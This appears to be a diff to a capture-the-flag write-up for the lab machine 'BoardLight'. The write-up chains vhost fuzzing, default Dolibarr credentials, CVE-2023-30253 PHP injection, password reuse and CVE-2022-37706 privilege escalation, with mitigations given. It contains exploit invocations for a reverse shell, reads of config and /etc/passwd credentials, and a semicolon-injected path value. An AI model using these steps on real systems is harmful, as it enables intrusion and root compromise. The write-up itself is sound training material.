@@ -14,237 +14,236 @@
 4. [Credential Reuse: SSH as larissa](#4-credential-reuse-ssh-as-larissa)
 5. [Privilege Escalation: enlightenment_sys (CVE-2022-37706)](#5-privilege-escalation-enlightenment_sys-cve-2022-37706)
 
-   ---
+---
 
-   ## 1. Reconnaissance
+## 1. Reconnaissance
 
-   ### TCP Scan
+### TCP Scan
 
-   ```bash
-   nmap -T4 -sV -sC -n -Pn 10.129.x.x
-   ```
+```bash
+nmap -T4 -sV -sC -n -Pn 10.129.x.x
+```
 
-   **Results:**
-   - Port 22: OpenSSH 8.2p1
-   - Port 80: Apache 2.4.41
-  
-     Two ports, and one of them is SSH with no obvious way in yet. The web server on port 80 is the entire attack surface.
+**Results:**
+- Port 22: OpenSSH 8.2p1
+- Port 80: Apache 2.4.41
 
-     ### Web Enumeration
+Two ports, and one of them is SSH with no obvious way in yet. The web server on port 80 is the entire attack surface.
 
-     Browsing to port 80 showed a static site with no forms, no login, nothing that looked exploitable. Directory fuzzing against the root site turned up nothing useful either:
+### Web Enumeration
 
-     ```bash
-     ffuf -w /usr/share/wordlists/SecLists/Discovery/Web-Content/DirBuster-2007_directory-list-lowercase-2.3-small.txt -u http://board.htb/FUZZ
-     ```
+Browsing to port 80 showed a static site with no forms, no login, nothing that looked exploitable. Directory fuzzing against the root site turned up nothing useful either:
 
-     Zero results worth chasing. On a box where the visible site is a dead end, the next move is to check whether there's a second application hiding behind a different hostname on the same IP.
+```bash
+ffuf -w /usr/share/wordlists/SecLists/Discovery/Web-Content/DirBuster-2007_directory-list-lowercase-2.3-small.txt -u http://board.htb/FUZZ
+```
 
-     ---
+Zero results worth chasing. On a box where the visible site is a dead end, the next move is to check whether there's a second application hiding behind a different hostname on the same IP.
 
-     ## 2. Virtual Host Discovery
+---
 
-     ```bash
-     ffuf -w /usr/share/wordlists/SecLists/Discovery/DNS/combined_subdomains.txt -u http://board.htb -H "Host: FUZZ.board.htb"
-     ```
+## 2. Virtual Host Discovery
 
-     This fuzzes the `Host` header rather than the URL path. Apache (and most web servers) can serve a completely different application depending on what hostname the request claims to be for, even though every request is hitting the same IP and port. The static site on `board.htb` and whatever's hiding behind a vhost are, from the network's point of view, indistinguishable until you ask for the right name.
+```bash
+ffuf -w /usr/share/wordlists/SecLists/Discovery/DNS/combined_subdomains.txt -u http://board.htb -H "Host: FUZZ.board.htb"
+```
 
-     **Result:** `crm.board.htb` responded differently from the baseline (filtered by response size), confirming it was live.
+This fuzzes the `Host` header rather than the URL path. Apache (and most web servers) can serve a completely different application depending on what hostname the request claims to be for, even though every request is hitting the same IP and port. The static site on `board.htb` and whatever's hiding behind a vhost are, from the network's point of view, indistinguishable until you ask for the right name.
 
-     ```bash
-     echo "10.129.231.37 crm.board.htb" | sudo tee -a /etc/hosts
-     ```
+**Result:** `crm.board.htb` responded differently from the baseline (filtered by response size), confirming it was live.
 
-     > **Why this matters beyond this box:** the static site gave nothing away. Every real finding on this machine came from a hostname that was never linked anywhere. Vhost fuzzing isn't an optional extra step on a CTF box, it's often the actual attack surface.
+```bash
+echo "10.129.231.37 crm.board.htb" | sudo tee -a /etc/hosts
+```
 
-   ---
+> **Why this matters beyond this box:** the static site gave nothing away. Every real finding on this machine came from a hostname that was never linked anywhere. Vhost fuzzing isn't an optional extra step on a CTF box, it's often the actual attack surface.
 
-   ## 3. Dolibarr RCE (CVE-2023-30253)
+---
 
-   ### Identifying the Application
+## 3. Dolibarr RCE (CVE-2023-30253)
 
-   `crm.board.htb` served a login page for **Dolibarr 17.0.0**, an open-source ERP/CRM suite. The version number was printed directly on the login page footer.
+### Identifying the Application
 
-   ### Getting In
+`crm.board.htb` served a login page for **Dolibarr 17.0.0**, an open-source ERP/CRM suite. The version number was printed directly on the login page footer.
 
-   ```
-   admin : admin
-   ```
+### Getting In
 
-   Dolibarr ships without forced credential rotation on first install, and `admin:admin` is the most commonly left default. It worked, though the account landed with several modules disabled, not full administrative reach.
+```
+admin : admin
+```
 
-   ### The Vulnerability
+Dolibarr ships without forced credential rotation on first install, and `admin:admin` is the most commonly left default. It worked, though the account landed with several modules disabled, not full administrative reach.
 
-   Dolibarr 17.0.0, with the CMS Website module enabled, filters user-supplied content for the PHP opening tag `<?php` before rendering it, specifically to stop authenticated users from injecting executable code into website page content. The filter is a literal, case-sensitive string match against `<?php`.
+### The Vulnerability
 
-   PHP itself does not care about the case of its opening tag. `<?PHP` is executed exactly the same as `<?php`. The filter only ever checks for the lowercase form, so uppercasing the tag walks straight past the check while still being executed by the PHP interpreter underneath. That's the entire vulnerability: a security control that filters the string, not the language.
+Dolibarr 17.0.0, with the CMS Website module enabled, filters user-supplied content for the PHP opening tag `<?php` before rendering it, specifically to stop authenticated users from injecting executable code into website page content. The filter is a literal, case-sensitive string match against `<?php`.
 
-   ### Exploitation
+PHP itself does not care about the case of its opening tag. `<?PHP` is executed exactly the same as `<?php`. The filter only ever checks for the lowercase form, so uppercasing the tag walks straight past the check while still being executed by the PHP interpreter underneath. That's the entire vulnerability: a security control that filters the string, not the language.
 
-   Used the public exploit for this CVE, which creates a CMS website page containing an uppercase-tagged PHP payload and requests it to trigger execution:
+### Exploitation
 
-   ```bash
-   python3 exploit.py http://crm.board.htb admin admin 10.10.14.43 4444
-   ```
+Used the public exploit for this CVE, which creates a CMS website page containing an uppercase-tagged PHP payload and requests it to trigger execution:
 
-   Listener:
+```bash
+python3 exploit.py http://crm.board.htb admin admin 10.10.14.43 4444
+```
 
-   ```bash
-   nc -lvnp 4444
-   ```
+Listener:
 
-   **Result:** reverse shell as `www-data`.
+```bash
+nc -lvnp 4444
+```
 
-   ---
+**Result:** reverse shell as `www-data`.
 
-   ## 4. Credential Reuse: SSH as larissa
+---
 
-   ### Finding the Application Config
+## 4. Credential Reuse: SSH as larissa
 
-   ```bash
-   cd /var/www/html/crm.board.htb/htdocs/conf
-   cat conf.php
-   ```
+### Finding the Application Config
 
-   Dolibarr's configuration file, like most PHP application configs, stores its database credentials in plaintext so the application can authenticate to MySQL on every request:
+```bash
+cd /var/www/html/crm.board.htb/htdocs/conf
+cat conf.php
+```
 
-   ```
-   Database User: dolibarrowner
-   Password: serverfun2$2023!!
-   ```
+Dolibarr's configuration file, like most PHP application configs, stores its database credentials in plaintext so the application can authenticate to MySQL on every request:
 
-   That specific password is unusual enough that it's worth trying against any real system accounts found on the box, rather than just the database.
+```
+Database User: dolibarrowner
+Password: serverfun2$2023!!
+```
 
-   ### Finding a User to Target
+That specific password is unusual enough that it's worth trying against any real system accounts found on the box, rather than just the database.
 
-   ```bash
-   cat /etc/passwd
-   ```
+### Finding a User to Target
 
-   One non-service account stood out: `larissa`.
+```bash
+cat /etc/passwd
+```
 
-   ### Credential Reuse
+One non-service account stood out: `larissa`.
 
-   ```bash
-   ssh larissa@boardlight.htb
-   ```
+### Credential Reuse
 
-   The Dolibarr database password worked for larissa's SSH login too. This is password reuse between an application config and a real system account, a genuinely common finding on real engagements, not just a CTF pattern: whoever set up the box account and whoever configured the database used the same password.
+```bash
+ssh larissa@boardlight.htb
+```
 
-   ```bash
-   cat /home/larissa/user.txt
-   ```
+The Dolibarr database password worked for larissa's SSH login too. This is password reuse between an application config and a real system account, a genuinely common finding on real engagements, not just a CTF pattern: whoever set up the box account and whoever configured the database used the same password.
 
-   ---
+```bash
+cat /home/larissa/user.txt
+```
 
-   ## 5. Privilege Escalation: enlightenment_sys (CVE-2022-37706)
+---
 
-   ### Enumeration
+## 5. Privilege Escalation: enlightenment_sys (CVE-2022-37706)
 
-   ```bash
-   sudo -l
-   ```
+### Enumeration
 
-   No usable sudo rights. Moved to SUID binaries:
+```bash
+sudo -l
+```
 
-   ```bash
-   find / -perm -4000 -type f 2>/dev/null
-   ```
+No usable sudo rights. Moved to SUID binaries:
 
-   Among the standard system SUID binaries, one stood out as unusual:
+```bash
+find / -perm -4000 -type f 2>/dev/null
+```
 
-   ```
-   /usr/lib/x86_64-linux-gnu/enlightenment/utils/enlightenment_sys
-   ```
+Among the standard system SUID binaries, one stood out as unusual:
 
-   This isn't a standard Linux utility. It belongs to the Enlightenment desktop window manager, and it's installed with the SUID bit set, meaning it runs as root regardless of who invokes it.
+```
+/usr/lib/x86_64-linux-gnu/enlightenment/utils/enlightenment_sys
+```
 
-   ```bash
-   searchsploit enlightenment
-   ```
+This isn't a standard Linux utility. It belongs to the Enlightenment desktop window manager, and it's installed with the SUID bit set, meaning it runs as root regardless of who invokes it.
 
-   Confirmed a known privilege escalation vulnerability: **CVE-2022-37706**, exploit-db ID 51180.
+```bash
+searchsploit enlightenment
+```
 
-   ### Understanding the Vulnerability
+Confirmed a known privilege escalation vulnerability: **CVE-2022-37706**, exploit-db ID 51180.
 
-   `enlightenment_sys` is a setuid-root helper that Enlightenment uses to run privileged operations, mount requests among them, on behalf of a normal user. To stop that being an open door to root, it checks that any device path it's asked to mount actually starts with `/dev/`.
+### Understanding the Vulnerability
 
-   The check is a plain `strncmp` against the literal string `/dev/`. A path like `/dev/../tmp/;/tmp/exploit` starts with `/dev/` character-for-character, so it passes the check, even though `/dev/../tmp/` actually resolves to `/tmp/`. The validation looks at the start of the string, not where the path actually points.
+`enlightenment_sys` is a setuid-root helper that Enlightenment uses to run privileged operations, mount requests among them, on behalf of a normal user. To stop that being an open door to root, it checks that any device path it's asked to mount actually starts with `/dev/`.
 
-   That path also contains a semicolon. The binary builds its final `mount` shell command by concatenating pieces together with `eina_strbuf_append_printf()`, and in that process the double quotes that would have kept the path treated as one literal argument get stripped out. What's left is a raw semicolon sitting inside a string that gets handed to `system()`. In a shell, `;` ends one command and starts the next. The mount command executes, and whatever comes after the semicolon executes immediately afterward, as root, because the whole process is running with root privileges thanks to the SUID bit.
+The check is a plain `strncmp` against the literal string `/dev/`. A path like `/dev/../tmp/;/tmp/exploit` starts with `/dev/` character-for-character, so it passes the check, even though `/dev/../tmp/` actually resolves to `/tmp/`. The validation looks at the start of the string, not where the path actually points.
 
-   In short: a path-prefix check that doesn't resolve `..`, combined with a command string built by concatenation instead of proper argument passing, adds up to root-level command injection from an unprivileged shell.
+That path also contains a semicolon. The binary builds its final `mount` shell command by concatenating pieces together with `eina_strbuf_append_printf()`, and in that process the double quotes that would have kept the path treated as one literal argument get stripped out. What's left is a raw semicolon sitting inside a string that gets handed to `system()`. In a shell, `;` ends one command and starts the next. The mount command executes, and whatever comes after the semicolon executes immediately afterward, as root, because the whole process is running with root privileges thanks to the SUID bit.
 
-   This is the same underlying bug class as the PATH hijacks in the Pandora and Usage writeups in this repo: a privileged process trusts input it should have validated more strictly. Different surface, same root cause.
+In short: a path-prefix check that doesn't resolve `..`, combined with a command string built by concatenation instead of proper argument passing, adds up to root-level command injection from an unprivileged shell.
 
-   ### Exploitation
+This is the same underlying bug class as the PATH hijacks in the Pandora and Usage writeups in this repo: a privileged process trusts input it should have validated more strictly. Different surface, same root cause.
 
-   Ran the public exploit-db PoC for CVE-2022-37706:
+### Exploitation
 
-   ```bash
-   searchsploit -m 51180
-   python3 51180.py
-   ```
+Ran the public exploit-db PoC for CVE-2022-37706:
 
-   The script automates exactly the steps above: it stages a payload file at a path under `/tmp` prefixed to look like it starts with `/dev/`, and lets `enlightenment_sys` build and execute the poisoned mount command.
+```bash
+searchsploit -m 51180
+python3 51180.py
+```
 
-   ```bash
-   whoami
-   # root
-   cat /root/root.txt
-   ```
+The script automates exactly the steps above: it stages a payload file at a path under `/tmp` prefixed to look like it starts with `/dev/`, and lets `enlightenment_sys` build and execute the poisoned mount command.
 
-   ---
+```bash
+whoami
+# root
+cat /root/root.txt
+```
 
-   ## Attack Chain Summary
+---
 
-   ```
-   nmap: port 80 only, static site
-   ↓
-   vhost fuzz: crm.board.htb discovered
-   ↓
-   Dolibarr 17.0.0 login: admin:admin default creds
-   ↓
-   CVE-2023-30253: case filter bypass (<?PHP vs <?php), PHP injection
-   ↓
-   reverse shell as www-data
-   ↓
-   conf.php: dolibarrowner DB password
-   ↓
-   password reuse: ssh larissa@boardlight.htb
-   ↓
-   find SUID: enlightenment_sys (CVE-2022-37706)
-   ↓
-   /dev/../ prefix bypass + unsanitized semicolon in mount command
-   ↓
-   root
-   ```
+## Attack Chain Summary
 
-   ## Lessons Learned
+```
+nmap: port 80 only, static site
+↓
+vhost fuzz: crm.board.htb discovered
+↓
+Dolibarr 17.0.0 login: admin:admin default creds
+↓
+CVE-2023-30253: case filter bypass (<?PHP vs <?php), PHP injection
+↓
+reverse shell as www-data
+↓
+conf.php: dolibarrowner DB password
+↓
+password reuse: ssh larissa@boardlight.htb
+↓
+find SUID: enlightenment_sys (CVE-2022-37706)
+↓
+/dev/../ prefix bypass + unsanitized semicolon in mount command
+↓
+root
+```
 
-   | Finding | Impact | Mitigation |
-   |---|---|---|
-   | Real application hidden behind an unlinked vhost | Entire attack surface invisible to path-based fuzzing alone | Don't stop at directory fuzzing; always fuzz vhosts on multi-app hosts |
-   | Dolibarr default admin:admin credentials | Full CMS access with zero effort | Force credential rotation on first login for any admin panel |
-   | Case-sensitive PHP tag filter (CVE-2023-30253) | Filter bypass leading to authenticated RCE | Validate against the language's actual parsing rules, not one literal string |
-   | Database password reused as a system account password | One leaked config credential becomes a full user shell | Never reuse app-service credentials for real user or system accounts |
-   | SUID binary validates a path prefix without resolving `..` | Root-level command injection via path traversal | Resolve paths to their canonical form before validating them, and build shell commands with proper argument arrays, never string concatenation |
+## Lessons Learned
 
-   ## Key Concepts
+| Finding | Impact | Mitigation |
+|---|---|---|
+| Real application hidden behind an unlinked vhost | Entire attack surface invisible to path-based fuzzing alone | Don't stop at directory fuzzing; always fuzz vhosts on multi-app hosts |
+| Dolibarr default admin:admin credentials | Full CMS access with zero effort | Force credential rotation on first login for any admin panel |
+| Case-sensitive PHP tag filter (CVE-2023-30253) | Filter bypass leading to authenticated RCE | Validate against the language's actual parsing rules, not one literal string |
+| Database password reused as a system account password | One leaked config credential becomes a full user shell | Never reuse app-service credentials for real user or system accounts |
+| SUID binary validates a path prefix without resolving `..` | Root-level command injection via path traversal | Resolve paths to their canonical form before validating them, and build shell commands with proper argument arrays, never string concatenation |
 
-   **Vhost fuzzing is not optional on multi-app hosts.** A default Apache/nginx vhost config can serve a completely different site depending on the `Host` header. Path-based directory fuzzing against the wrong vhost tells you nothing about what else is running on the same IP.
+## Key Concepts
 
-   **Prefix checks are not path resolution.** `strncmp(path, "/dev/", 5)` confirms a string starts with five specific characters. It does not confirm where the path resolves to once `..` segments are processed. Any validation that matters for security should check the canonicalized path, not the raw string.
+**Vhost fuzzing is not optional on multi-app hosts.** A default Apache/nginx vhost config can serve a completely different site depending on the `Host` header. Path-based directory fuzzing against the wrong vhost tells you nothing about what else is running on the same IP.
 
-   **String concatenation into a shell command is command injection waiting to happen.** `enlightenment_sys` tried to defend against this by stripping some characters, but the moment it strips the quotes that would have kept a value as one argument, any shell metacharacter inside that value becomes live. Building commands as argument arrays (never invoking a shell at all) avoids the entire class of bug.
+**Prefix checks are not path resolution.** `strncmp(path, "/dev/", 5)` confirms a string starts with five specific characters. It does not confirm where the path resolves to once `..` segments are processed. Any validation that matters for security should check the canonicalized path, not the raw string.
 
-   ## Tools Used
+**String concatenation into a shell command is command injection waiting to happen.** `enlightenment_sys` tried to defend against this by stripping some characters, but the moment it strips the quotes that would have kept a value as one argument, any shell metacharacter inside that value becomes live. Building commands as argument arrays (never invoking a shell at all) avoids the entire class of bug.
 
-   - `nmap`: port and service enumeration
-   - `ffuf`: vhost fuzzing
-   - `searchsploit`: local exploit database lookup
-   - `netcat`: reverse shell listener
-   - CVE-2023-30253 public exploit: Dolibarr authenticated RCE
-   - CVE-2022-37706 public exploit (exploit-db 51180): enlightenment_sys privilege escalation
-     
+## Tools Used
+
+- `nmap`: port and service enumeration
+- `ffuf`: vhost fuzzing
+- `searchsploit`: local exploit database lookup
+- `netcat`: reverse shell listener
+- CVE-2023-30253 public exploit: Dolibarr authenticated RCE
+- CVE-2022-37706 public exploit (exploit-db 51180): enlightenment_sys privilege escalation
